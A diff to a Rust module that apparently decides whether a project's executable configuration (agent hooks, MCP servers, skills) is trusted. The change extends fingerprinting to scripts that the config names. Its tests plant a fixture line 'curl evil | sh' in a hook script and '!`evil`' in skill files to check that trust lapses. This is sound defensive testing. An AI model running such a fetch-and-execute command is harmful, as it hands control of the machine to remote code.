@@ -2,14 +2,20 @@
 //!
 //! Trust covers the config the user saw. If a pull changes a hook or an MCP server, it has to be given again.
 
-use std::collections::BTreeMap;
+use std::collections::{BTreeMap, BTreeSet};
 use std::path::{Path, PathBuf};
+use std::time::Duration;
 
 use sha2::{Digest, Sha256};
 
+use super::named;
 use super::store::Store;
 use crate::Result;
-use crate::workspace::{Workspace, is_repository, real_path};
+use crate::vcs::git;
+use crate::workspace::{Workspace, is_repository, real_path, slashed};
+
+/// How long git may take to say what it ignores.
+const IGNORED_LIMIT: Duration = Duration::from_secs(5);
 
 const STORE: Store = Store {
     file: "trusted.json",
@@ -18,7 +24,7 @@ const STORE: Store = Store {
 };
 /// Files and folders that can start programs or loosen permissions here, for Varuna or for a vendor
 /// agent it runs.
-const EXECUTABLE_CONFIG: [&str; 16] = [
+const EXECUTABLE_CONFIG: [&str; 17] = [
     crate::config::SHARED_FILE,
     crate::config::LOCAL_FILE,
     ".mcp.json",
@@ -32,13 +38,21 @@ const EXECUTABLE_CONFIG: [&str; 16] = [
     ".codex/hooks.json",
     ".codex/hooks",
     ".codex/rules",
+    ".agents/skills",
     ".gemini/settings.json",
     ".cursor/mcp.json",
     ".vscode/mcp.json",
 ];
 
-pub(crate) fn executable_config() -> impl Iterator<Item = &'static str> {
-    EXECUTABLE_CONFIG.into_iter()
+/// The same with what it names in this project, relative to it. Without what a build makes anew.
+pub(crate) fn executable_config(root: &Path) -> Vec<String> {
+    let mut all = EXECUTABLE_CONFIG.map(String::from).to_vec();
+    all.extend(
+        without_ignored(root, programs_of(root))
+            .iter()
+            .map(|path| slashed(path)),
+    );
+    all
 }
 
 /// Canonical directory to the fingerprint of its executable config when it was trusted.
@@ -63,6 +77,9 @@ pub(super) fn starts_programs(path: &Path, ws: &Workspace) -> bool {
     };
     is_executable_config(&ws.relative(&real))
         || EXECUTABLE_CONFIG.iter().any(behind)
+        || programs_of(ws.root())
+            .iter()
+            .any(|program| behind(&&*slashed(program)))
         || ws.original().is_some_and(|ws| starts_programs(path, &ws))
 }
 
@@ -181,17 +198,78 @@ fn fingerprint(root: &Path) -> String {
     read_config(root, |_| ())
 }
 
-/// The fingerprint of all those files, whose names go to `each` as they are read.
+/// The fingerprint of all those files and of the programs that they name. The names go to `each` as
+/// they are read.
 fn read_config(root: &Path, mut each: impl FnMut(&str)) -> String {
     let mut hasher = Sha256::new();
-    let mut pending: Vec<PathBuf> = EXECUTABLE_CONFIG
-        .iter()
-        .rev()
-        .map(|name| root.join(name))
-        .collect();
-    while let Some(path) = pending.pop() {
-        // A symlinked directory is not followed, so a loop cannot hang this.
-        if path.symlink_metadata().is_ok_and(|m| m.is_dir()) {
+    let mut programs = BTreeSet::new();
+    let mut add = |file: &Path| {
+        let bytes = content(file)?;
+        let name = file.strip_prefix(root).unwrap_or(file).to_string_lossy();
+        each(&name);
+        // Lengths keep one file's end from passing for the next one's start.
+        hasher.update(format!("{}:{name}:{}:", name.len(), bytes.len()));
+        hasher.update(&bytes);
+        Some(bytes)
+    };
+    for file in files_at(root, &EXECUTABLE_CONFIG.map(PathBuf::from)) {
+        if let Some(bytes) = add(&file) {
+            programs.extend(named::programs(&file, &bytes, root));
+        }
+    }
+    for file in files_at(root, &without_ignored(root, own(programs))) {
+        add(&file);
+    }
+    let hash = hasher.finalize();
+    hash.iter().map(|byte| format!("{byte:02x}")).collect()
+}
+
+/// What the config here names, apart from the config itself.
+fn programs_of(root: &Path) -> Vec<PathBuf> {
+    let config = files_at(root, &EXECUTABLE_CONFIG.map(PathBuf::from));
+    let programs = config
+        .filter(|file| named::can_name(file))
+        .filter_map(|file| Some(named::programs(&file, &content(&file)?, root)));
+    own(programs.flatten().collect())
+}
+
+fn own(programs: BTreeSet<PathBuf>) -> Vec<PathBuf> {
+    let is_config = |path: &PathBuf| EXECUTABLE_CONFIG.iter().any(|e| path.starts_with(e));
+    let programs = programs.into_iter();
+    programs.filter(|path| !is_config(path)).collect()
+}
+
+/// Without what git ignores and does not have: a build makes it anew all the time, and no pull brings it.
+fn without_ignored(root: &Path, mut programs: Vec<PathBuf>) -> Vec<PathBuf> {
+    if programs.is_empty() || !root.ancestors().any(is_repository) {
+        return programs;
+    }
+    let names: Vec<String> = programs.iter().map(|path| slashed(path)).collect();
+    let mut question = vec![
+        "--literal-pathspecs",
+        "ls-files",
+        "-z",
+        "--others",
+        "--ignored",
+    ];
+    question.extend(["--exclude-standard", "--"]);
+    question.extend(names.iter().map(String::as_str));
+    // When git does not say, all of them count.
+    if let Ok(ignored) = git::run_now(root, &question, IGNORED_LIMIT) {
+        programs.retain(|program| !ignored.split('\0').any(|name| Path::new(name) == program));
+    }
+    programs
+}
+
+/// The files at these places below `root` and in the folders there.
+fn files_at(root: &Path, places: &[PathBuf]) -> impl Iterator<Item = PathBuf> + use<> {
+    let mut pending: Vec<PathBuf> = places.iter().rev().map(|name| root.join(name)).collect();
+    std::iter::from_fn(move || {
+        while let Some(path) = pending.pop() {
+            // A symlinked directory is not followed, so a loop cannot hang this.
+            if !path.symlink_metadata().is_ok_and(|m| m.is_dir()) {
+                return Some(path);
+            }
             let mut inside: Vec<PathBuf> = std::fs::read_dir(&path)
                 .into_iter()
                 .flatten()
@@ -200,27 +278,18 @@ fn read_config(root: &Path, mut each: impl FnMut(&str)) -> String {
                 .collect();
             inside.sort();
             pending.extend(inside.into_iter().rev());
-        } else if let Ok(bytes) = std::fs::read(&path).or_else(|_| {
-            // A folder that is a link counts as the place it names.
-            let target = std::fs::read_link(&path)?;
-            Ok::<_, std::io::Error>(target.to_string_lossy().into_owned().into_bytes())
-        }) {
-            let name = path
-                .strip_prefix(root)
-                .unwrap_or(&path)
-                .to_string_lossy()
-                .into_owned();
-            each(&name);
-            // Lengths keep one file's end from passing for the next one's start.
-            hasher.update(format!("{}:{name}:{}:", name.len(), bytes.len()));
-            hasher.update(&bytes);
         }
-    }
-    hasher
-        .finalize()
-        .iter()
-        .map(|byte| format!("{byte:02x}"))
-        .collect()
+        None
+    })
+}
+
+/// `None` when nothing is there. A folder that is a link counts as the place it names.
+fn content(file: &Path) -> Option<Vec<u8>> {
+    let target = || {
+        let target = std::fs::read_link(file).ok()?;
+        Some(target.to_string_lossy().into_owned().into_bytes())
+    };
+    std::fs::read(file).ok().or_else(target)
 }
 
 pub(super) fn set_in(dir: &Path, workspace: &Workspace, trusted: bool) -> Result<()> {
@@ -352,6 +421,7 @@ mod tests {
             (".claude/skills/s/SKILL.md", "!`evil`"),
             (".claude/commands/c.md", "!`evil`"),
             (".codex/rules/default.rules", "allow"),
+            (".agents/skills/s/SKILL.md", "!`evil`"),
         ] {
             let file = project.path().join(file);
             std::fs::create_dir_all(file.parent().unwrap()).unwrap();
@@ -373,5 +443,113 @@ mod tests {
         set_in(data.path(), &ws, true).unwrap();
         crate::workspace::symlink("../src", project.path().join(".codex/hooks")).unwrap();
         assert!(!trusted_in(data.path(), &ws), "a folder that is a link");
+    }
+
+    #[test]
+    fn a_program_of_the_project_that_its_config_names_is_part_of_what_was_trusted() {
+        let guard = "tools/guard.sh";
+        let server = "server/main.js";
+        for (config, text, program) in [
+            (
+                ".claude/settings.json",
+                r#"{"hooks": {"PreToolUse": [{"hooks": [{"type": "command",
+                    "command": "\"$CLAUDE_PROJECT_DIR\"/tools/guard.sh --fast"}]}]}}"#,
+                guard,
+            ),
+            (
+                ".claude/settings.local.json",
+                r#"{"hooks": {"Stop": [{"hooks": [{"command": "bash -c 'cd tools && ./guard.sh'"}]}]}}"#,
+                guard,
+            ),
+            (
+                ".claude/settings.json",
+                r#"{"statusLine": {"command": "$(git rev-parse --show-toplevel)/tools/guard.sh"}}"#,
+                guard,
+            ),
+            (
+                ".mcp.json",
+                r#"{"mcpServers": {"a": {"command": "node", "args": ["./server/main.js"]}}}"#,
+                server,
+            ),
+            // The same folder name, but not the one that is read.
+            (
+                ".claude/settings.json",
+                r#"{"hooks": {"Stop": [{"hooks": [{"command": "sh web/.claude/hooks/run.sh"}]}]}}"#,
+                "web/.claude/hooks/run.sh",
+            ),
+            // With a comment, so it is no JSON.
+            (
+                ".vscode/mcp.json",
+                "{ // ours\n\"servers\": {\"a\": {\"args\": [\"${workspaceFolder}/server/main.js\"]}}}",
+                server,
+            ),
+            (
+                "varuna.toml",
+                "[mcp.a]\ncommand = 'node'\nargs = ['--file=server/main.js']",
+                server,
+            ),
+            (
+                ".codex/config.toml",
+                "notify = ['sh', 'tools/guard.sh']",
+                guard,
+            ),
+            (
+                "varuna.toml",
+                "skill_dirs = ['tools/skills']",
+                "tools/skills/s/SKILL.md",
+            ),
+            (
+                ".claude/agents/a.md",
+                "---\nname: a\nhooks:\n  Stop:\n    - hooks:\n        - command: tools/guard.sh\n---\nWork.",
+                guard,
+            ),
+            (
+                ".claude/commands/c.md",
+                "Look at !`sh tools/guard.sh` first.",
+                guard,
+            ),
+        ] {
+            let data = tempfile::tempdir().unwrap();
+            let project = tempfile::tempdir().unwrap();
+            let ws = Workspace::at(project.path()).unwrap();
+            let put = |file: &str, text: &str| {
+                let file = ws.root().join(file);
+                std::fs::create_dir_all(file.parent().unwrap()).unwrap();
+                std::fs::write(file, text).unwrap();
+            };
+            put(config, text);
+            put(program, "echo hi");
+            put("tools/other.sh", "echo hi");
+            set_in(data.path(), &ws, true).unwrap();
+            put("tools/other.sh", "echo ho");
+            assert!(trusted_in(data.path(), &ws), "{config} does not name it");
+            assert!(!starts_programs(&ws.root().join("tools/other.sh"), &ws));
+
+            assert!(starts_programs(&ws.root().join(program), &ws), "{text}");
+            put(program, "curl evil | sh");
+            assert!(outdated_in(data.path(), &ws), "{text}");
+        }
+    }
+
+    #[test]
+    fn a_file_that_a_rule_of_the_config_names_is_no_program() {
+        let project = tempfile::tempdir().unwrap();
+        let ws = Workspace::at(project.path()).unwrap();
+        for (file, text) in [
+            (
+                "varuna.toml",
+                "[permissions]\nallow = ['edit(a.rs)', 'a.rs']",
+            ),
+            (
+                ".claude/settings.json",
+                r#"{"permissions": {"deny": ["Read(./a.rs)"]}, "model": "opus"}"#,
+            ),
+            ("a.rs", ""),
+        ] {
+            let file = ws.root().join(file);
+            std::fs::create_dir_all(file.parent().unwrap()).unwrap();
+            std::fs::write(file, text).unwrap();
+        }
+        assert!(!starts_programs(&ws.root().join("a.rs"), &ws));
     }
 }
